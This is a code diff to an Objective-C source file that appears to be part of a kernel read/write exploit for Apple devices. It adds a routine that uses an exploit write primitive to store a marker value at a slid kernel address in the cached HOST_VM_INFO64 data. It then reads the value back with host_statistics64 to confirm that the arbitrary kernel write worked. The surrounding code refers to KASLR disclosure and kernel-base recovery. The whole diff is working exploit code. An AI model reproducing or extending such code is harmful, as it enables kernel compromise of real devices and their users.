@@ -7,12 +7,43 @@
 #import <errno.h>
 #import <fcntl.h>
 #import <limits.h>
+#import <mach/mach_host.h>
 #import <sys/sysctl.h>
 #import <sys/time.h>
 #import <string.h>
 #import <unistd.h>
 
 static NSString *const KRWErrorDomain = @"com.0xjohnny.krw";
+
+// The S9 proof treats HOST_VM_INFO64 as an opaque 0x1a0-byte cache. Using an
+// exact-size stand-in keeps this test independent of the host SDK's layout.
+typedef struct {
+    uint64_t words[0x34];
+} KRWS9VMStatistics64;
+
+static const mach_msg_type_number_t KRWS9HostVMInfo64Count = 0x68;
+_Static_assert(sizeof(KRWS9VMStatistics64) == 0x1a0,
+               "S9 HOST_VM_INFO64 cache must be 0x1a0 bytes");
+
+static NSData *S9HostVMInfo64Copy(NSUInteger calls,
+                                  kern_return_t *lastReturn,
+                                  mach_msg_type_number_t *lastCount) {
+    if (calls == 0) calls = 1;
+    KRWS9VMStatistics64 stats = {0};
+    kern_return_t result = KERN_FAILURE;
+    mach_msg_type_number_t count = 0;
+    for (NSUInteger index = 0; index < calls; ++index) {
+        memset(&stats, 0, sizeof(stats));
+        count = KRWS9HostVMInfo64Count;
+        result = host_statistics64(mach_host_self(), HOST_VM_INFO64,
+                                   (host_info64_t)&stats, &count);
+        if (result != KERN_SUCCESS || count != KRWS9HostVMInfo64Count) break;
+    }
+    if (lastReturn) *lastReturn = result;
+    if (lastCount) *lastCount = count;
+    if (result != KERN_SUCCESS || count != KRWS9HostVMInfo64Count) return nil;
+    return [NSData dataWithBytes:&stats length:sizeof(stats)];
+}
 
 static const unsigned kKASLRDisclosureTimeoutSeconds = 60;
 static const NSTimeInterval kActivationQuiesceTimeout = 180.0;
@@ -822,6 +853,13 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     self.runtimeKernelBase = base;
     self.scratchAddress = scratch;
     self.ready = YES;
+    // A completed load does not prove that the S9 store landed. On legacy
+    // planes, observe one harmless cached-statistics write before continuing.
+    if ([self needsS9StoreProof] &&
+        ![self proveS9StoreWithError:error]) {
+        self.ready = NO;
+        return NO;
+    }
     const BOOL isH12 = _target.hwxCPUSubtype == 3;
     const BOOL usesComposedExact = _target.transientZeroWrite;
     if (usesComposedExact && !isH12) {
@@ -1056,6 +1094,52 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         ![self closeStableSocketCarrierWithError:error]) return NO;
     _primitives = (KRWPrimitivePair){0};
     return YES;
+}
+
+- (BOOL)needsS9StoreProof {
+    return _target.hwxCPUSubtype == 9 &&
+        _target.readPostObjectLinkOffset == 0;
+}
+
+// Store a known value into the cached HOST_VM_INFO64 reply and read it back
+// with host_statistics64. The kernel refreshes that cache about once a second,
+// so the proof value does not need to be restored.
+- (BOOL)proveS9StoreWithError:(NSError **)error {
+    static const NSUInteger kProofOffset = 0x30;
+    static const uint64_t kProofValue = 0x00000a5a5a5a5a50ULL;
+    static const NSUInteger kProofAttempts = 4;
+    uint64_t relay = 0;
+    if (__builtin_add_overflow(_target.hostVMInfo64DataBase, self.slide,
+                               &relay) ||
+        kProofOffset + sizeof(uint64_t) > _target.hostVMInfo64Size) {
+        return [self fail:@"S9 store proof address overflow"
+                     code:23 error:error];
+    }
+    uint64_t before = 0, after = 0;
+    for (NSUInteger attempt = 1; attempt <= kProofAttempts; ++attempt) {
+        kern_return_t kr = KERN_FAILURE;
+        mach_msg_type_number_t count = 0;
+        // Fill the cache and use its rate limit so the next call returns the
+        // cached bytes until the kernel refreshes them.
+        NSData *prime = S9HostVMInfo64Copy(16, &kr, &count);
+        if (!prime) break;
+        before = KRWRead64(prime, kProofOffset);
+        if (![self write64MaxAtAddress:relay + kProofOffset value:kProofValue
+                                 error:error]) return NO;
+        NSData *written = S9HostVMInfo64Copy(1, &kr, &count);
+        after = written ? KRWRead64(written, kProofOffset) : 0;
+        const BOOL landed = before != kProofValue && after == kProofValue;
+        [self emit:[NSString stringWithFormat:
+            @"S9_STORE_PROOF attempt=%lu before=%@ after=%@ landed=%d",
+            (unsigned long)attempt, KRWHex64(before), KRWHex64(after), landed]];
+        if (landed) return YES;
+        // A refresh between the store and readback looks like a miss. Retry in
+        // a fresh cache window, but never continue without an observed store.
+        usleep(1100 * 1000);
+    }
+    return [self fail:[NSString stringWithFormat:
+        @"S9 store loaded but was not observed: before=%@ after=%@",
+        KRWHex64(before), KRWHex64(after)] code:23 error:error];
 }
 
 @end
